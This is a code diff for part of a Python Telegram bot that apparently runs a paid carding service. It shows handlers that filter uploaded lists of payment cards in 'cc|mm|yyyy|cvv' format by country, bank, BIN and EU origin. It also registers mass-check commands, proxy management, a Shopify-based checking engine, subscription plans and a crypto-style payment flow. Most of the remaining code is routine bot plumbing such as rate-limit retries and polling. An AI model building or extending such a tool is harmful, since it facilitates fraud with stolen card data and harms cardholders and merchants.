+                (E_STAR, "𝗧𝗼𝘁𝗮𝗹", str(total)),
+                (E_OK, "𝗡𝗼𝗻-𝗘𝗨", str(len(unique))),
+                (E_TRASH, "𝗘𝗨 𝗥𝗲𝗺𝗼𝘃𝗲𝗱", str(eu_hits)),
+                (E_TRASH, "𝗗𝘂𝗽𝗲𝘀", str(dupes)),
+                (E_BOLT, "𝗙𝗼𝗿𝗺𝗮𝘁", "cc|mm|yyyy|cvv"),
+            ],
+            footer_label="𝗙𝗶𝗹𝘁𝗲𝗿𝗲𝗱 𝗯𝘆",
+        )
+        await _send_file_result(message, status, unique, cap, "feu_nonEU")
+    except Exception as e:
+        await status.edit_text(
+            f"{ui_head('𝗙𝗜𝗟𝗧𝗘𝗥 𝗘𝗨', E_FAIL)}\n\n"
+            f"{ui_kv('𝗘𝗿𝗿𝗼𝗿', f'<code>{html.escape(str(e))}</code>', mono=False)}",
+            parse_mode="HTML",
+        )
+
+async def fco_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    tokens = message.text.split()
+    if len(tokens) < 2:
+        await message.reply(
+            f"{ui_head('𝗙𝗜𝗟𝗧𝗘𝗥 𝗖𝗢𝗨𝗡𝗧𝗥𝗬', E_WARN)}\n\n"
+            f"{ui_cmd('/fco US', 'reply to a .txt file')}",
+            parse_mode="HTML",
+        )
+        return
+    if not _need_reply_file(message):
+        await message.reply(
+            f"{ui_head('𝗙𝗜𝗟𝗧𝗘𝗥 𝗖𝗢𝗨𝗡𝗧𝗥𝗬', E_WARN)}\n\n"
+            f"{ui_note('Reply to a .txt file with the cards')}",
+            parse_mode="HTML",
+        )
+        return
+    await _filter_by_bin_field(message, "𝗖𝗢𝗨𝗡𝗧𝗥𝗬", "country", " ".join(tokens[1:]))
+
+async def fbank_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    tokens = message.text.split()
+    if len(tokens) < 2:
+        await message.reply(
+            f"{ui_head('𝗙𝗜𝗟𝗧𝗘𝗥 𝗕𝗔𝗡𝗞', E_WARN)}\n\n"
+            f"{ui_cmd('/fbank Chase', 'reply to a .txt file')}",
+            parse_mode="HTML",
+        )
+        return
+    if not _need_reply_file(message):
+        await message.reply(
+            f"{ui_head('𝗙𝗜𝗟𝗧𝗘𝗥 𝗕𝗔𝗡𝗞', E_WARN)}\n\n"
+            f"{ui_note('Reply to a .txt file with the cards')}",
+            parse_mode="HTML",
+        )
+        return
+    await _filter_by_bin_field(message, "𝗕𝗔𝗡𝗞", "bank", " ".join(tokens[1:]))
+
+# ── Bot setup ─────────────────────────────────────────────────────────────────
+
+# Created lazily so it binds to the loop the bot actually runs on.
+_api_sem: asyncio.Semaphore | None = None
+
+def _get_api_sem() -> asyncio.Semaphore:
+    global _api_sem
+    if _api_sem is None:
+        _api_sem = asyncio.Semaphore(_API_MAX_INFLIGHT)
+    return _api_sem
+
+class ResilientBot(Bot):
+    """Bot with flood-wait retries at the single Telegram API choke point.
+
+    At 400-500 concurrent users 429/RetryAfter is unavoidable. Every aiogram
+    method funnels through `request()`, so retrying here keeps final messages
+    deliverable instead of turning a rate limit into a lost reply. The
+    semaphore bounds sockets during a burst and is released while sleeping.
+    """
+
+    async def request(self, method, data=None, files=None, **kwargs):
+        # Multipart bodies cannot be replayed after a failed attempt (the file
+        # stream is already consumed), so uploads get one shot - exactly the
+        # old behaviour - while text calls get flood-wait retries.
+        attempts = 1 if files else _API_RETRY_LIMIT + 1
+        for attempt in range(attempts):
+            try:
+                async with _get_api_sem():
+                    return await super().request(
+                        method, data=data, files=files, **kwargs)
+            except RetryAfter as exc:
+                if attempt >= attempts - 1:
+                    raise
+                wait = (getattr(exc, "timeout", None)
+                        or getattr(exc, "retry_after", None) or 1.0)
+                await asyncio.sleep(min(float(wait), 60.0) + random.uniform(0.0, 0.5))
+
+bot = ResilientBot(token=BOT_TOKEN, connections_limit=500)
+storage = MemoryStorage()
+dp = Dispatcher(bot, storage=storage)
+
+@dp.errors_handler(exception=MessageNotModified)
+async def _ignore_not_modified(update, error):
+    return True
+
+@dp.errors_handler(exception=MessageToEditNotFound)
+async def _ignore_edit_not_found(update, error):
+    return True
+
+@dp.errors_handler(exception=InvalidQueryID)
+async def _ignore_invalid_query(update, error):
+    return True
+
+dp.middleware.setup(JoinGuardMiddleware())
+
+# FSM message handlers — must be registered BEFORE generic command handlers
+dp.register_message_handler(shop_txid_message, state=ShopStates.entering_txid, content_types=["text"])
+dp.register_message_handler(planedit_field_handler, state=PlanEditStates.waiting_field_value, content_types=["text"])
+dp.register_message_handler(planedit_add_handler, state=PlanEditStates.waiting_add_line, content_types=["text"])
+dp.register_message_handler(proxy_add_message, state=ProxyStates.waiting_add, content_types=["text"])
+dp.register_message_handler(proxy_add_document, state=ProxyStates.waiting_add, content_types=["document"])
+dp.register_message_handler(auto_forward_card_file, content_types=["document"])
+dp.register_message_handler(proxy_remove_message, state=ProxyStates.waiting_remove, content_types=["text"])
+dp.register_message_handler(exp_qty_message_handler, state=ExpStates.waiting_qty, content_types=["text"])
+
+dp.register_message_handler(start_handler, commands=["start"])
+dp.register_message_handler(proxy_handler, commands=["proxy"])
+dp.register_message_handler(add_adm_handler, commands=["add_adm", "rm_adm"])
+dp.register_message_handler(gkey_handler, commands=["gkey"])
+dp.register_message_handler(redeem_handler, commands=["redeem"])
+dp.register_message_handler(bal_handler, commands=["bal"])
+dp.register_message_handler(addp_handler, commands=["addp"])
+dp.register_message_handler(set_lmt_handler, commands=["set_lmt"])
+dp.register_message_handler(rmp_handler, commands=["rmp"])
+dp.register_message_handler(sys_proxy_handler, commands=["sys_proxy"])
+dp.register_message_handler(top_handler, commands=["top"])
+dp.register_message_handler(usersp_handler, commands=["usersp"])
+dp.register_message_handler(stats_handler, commands=["stats"])
+dp.register_message_handler(broad_handler, commands=["broad"])
+dp.register_message_handler(export_handler, commands=["export"])
+dp.register_message_handler(import_handler, commands=["import"])
+dp.register_message_handler(spoiler_handler, commands=["spoiler"])
+dp.register_message_handler(sh_handler, commands=["sh"])
+dp.register_message_handler(msh_handler, commands=["msh"])
+dp.register_message_handler(clean_handler, commands=["clean"])
+dp.register_message_handler(split_handler, commands=["split"])
+dp.register_message_handler(fbin_handler, commands=["fbin"])
+dp.register_message_handler(fco_handler, commands=["fco"])
+dp.register_message_handler(fbank_handler, commands=["fbank"])
+dp.register_message_handler(feu_handler, commands=["feu"])
+dp.register_message_handler(bin_handler, commands=["bin"])
+dp.register_message_handler(f_handler, commands=["f"])
+dp.register_message_handler(exp_handler, commands=["exp"])
+dp.register_callback_query_handler(exp_source_callback, lambda c: c.data and c.data.startswith("exp_src:"), state="*")
+dp.register_callback_query_handler(exp_back_sources_callback, lambda c: c.data == "exp_back_sources", state="*")
+dp.register_callback_query_handler(exp_cancel_callback, lambda c: c.data == "exp_cancel", state="*")
+
+# Shop payment flow callbacks (FSM-aware, must use state="*" to work in any state)
+dp.register_callback_query_handler(shop_paid_callback, lambda c: c.data == "shop:paid", state="*")
+dp.register_callback_query_handler(shop_cancel_callback, lambda c: c.data == "shop:cancel", state="*")
+
+# Order approve/reject (owner only)
+dp.register_callback_query_handler(order_approve_callback, lambda c: c.data and c.data.startswith("shopord:a:"), state="*")
+dp.register_callback_query_handler(order_reject_callback, lambda c: c.data and c.data.startswith("shopord:r:"), state="*")
+
+# Buy plan needs FSM access to store plan data
+dp.register_callback_query_handler(callback_buy_plan, lambda c: c.data and c.data.startswith("buy:"), state="*")
+
+dp.register_callback_query_handler(verify_join_callback, lambda c: c.data == "verify_join", state="*")
+
+dp.register_callback_query_handler(msh_stop_callback, lambda c: c.data and c.data.startswith("msh_stop:"), state="*")
+dp.register_callback_query_handler(msh_recheck_callback, lambda c: c.data and c.data.startswith("msh_recheck:"), state="*")
+dp.register_callback_query_handler(fb_callback, lambda c: c.data and c.data.startswith("fb:"), state="*")
+dp.register_callback_query_handler(callback_tools, lambda c: c.data == "joined_tools")
+dp.register_callback_query_handler(callback_tools_menu, lambda c: c.data == "joined_tools_menu")
+dp.register_callback_query_handler(callback_pxy_add, lambda c: c.data == "pxy:add", state="*")
+dp.register_callback_query_handler(callback_pxy_check, lambda c: c.data == "pxy:check", state="*")
+dp.register_callback_query_handler(callback_pxy_remove, lambda c: c.data == "pxy:remove", state="*")
+dp.register_callback_query_handler(callback_account, lambda c: c.data == "joined_account")
+dp.register_callback_query_handler(callback_back, lambda c: c.data == "joined_back")
+dp.register_callback_query_handler(callback_owner_panel, lambda c: c.data == "owner_panel")
+dp.register_callback_query_handler(callback_admin_panel, lambda c: c.data == "admin_panel")
+dp.register_callback_query_handler(callback_botctl_toggle, lambda c: c.data == "botctl:toggle", state="*")
+dp.register_callback_query_handler(callback_botctl_restart, lambda c: c.data == "botctl:restart", state="*")
+dp.register_callback_query_handler(callback_planedit, lambda c: c.data and c.data.startswith(PE), state="*")
+dp.register_callback_query_handler(usersp_page_callback, lambda c: c.data and c.data.startswith("usersp:"))
+
+async def _on_startup(_dp):
+    # Runs inside the actual polling loop, so this binds the big worker pool to
+    # the loop the bot really uses (not the import-time loop).
+    loop = asyncio.get_event_loop()
+    _install_worker_pool(loop)
+    logger.info(
+        "Worker pools installed: fast=%d threads, heavy=%d threads, heavy_cap=%d",
+        _FAST_POOL_SIZE, _HEAVY_POOL_SIZE, _HEAVY_MAX,
+    )
+    # Settings/orders live in a file, or on a mounted volume — log which,
+    # so a blank-wallet or lost-orders bug is one log line away.
+    logger.info("State: %s", describe_state())
+    logger.info("Shopify engine: %s", SHOPIFY_API_URL)
+
+def _run_polling_with_retries():
+    retry_delay = 5
+    max_retry_delay = 60
+    while True:
+        try:
+            logger.info("Starting polling loop...")
+            executor.start_polling(
+                dp,
+                skip_updates=True,
+                on_startup=_on_startup,
+                # Only update types this bot registers. Smaller payloads and no
+                # wasted parsing of chat_member / edited_message traffic.
+                allowed_updates=["message", "callback_query"],
+                relax=0.05,
+            )
+            logger.warning("Polling exited normally, restarting in %ss", retry_delay)
+        except KeyboardInterrupt:
+            logger.info("Stopping.")
+            break
+        except Exception:
+            logger.exception("Polling crashed. Retrying in %ss", retry_delay)
+        time.sleep(retry_delay)
+        retry_delay = min(retry_delay * 2, max_retry_delay)
+
+if __name__ == "__main__":
+    init_db()
+    asyncio.set_event_loop(asyncio.new_event_loop())
+    if os.getenv("LB_ENABLED", "").strip().lower() in {"1", "true", "yes", "on"}:
+        # Load-balanced mode: this process stops handling updates and becomes
+        # the single Telegram consumer plus shard router; one child process per
+        # shard runs these handlers. Default transport is the children's stdin
+        # (no dependencies); LB_MODE=redis gets the durable queue instead.
+        # See loadbalancer/README.md.
+        if (os.getenv("LB_MODE") or "simple").strip().lower() == "redis":
+            from loadbalancer.lb.standalone import main as _lb_main
+        else:
+            from loadbalancer.lb.simple import main as _lb_main
+        _lb_main()
+    else:
+        _run_polling_with_retries()
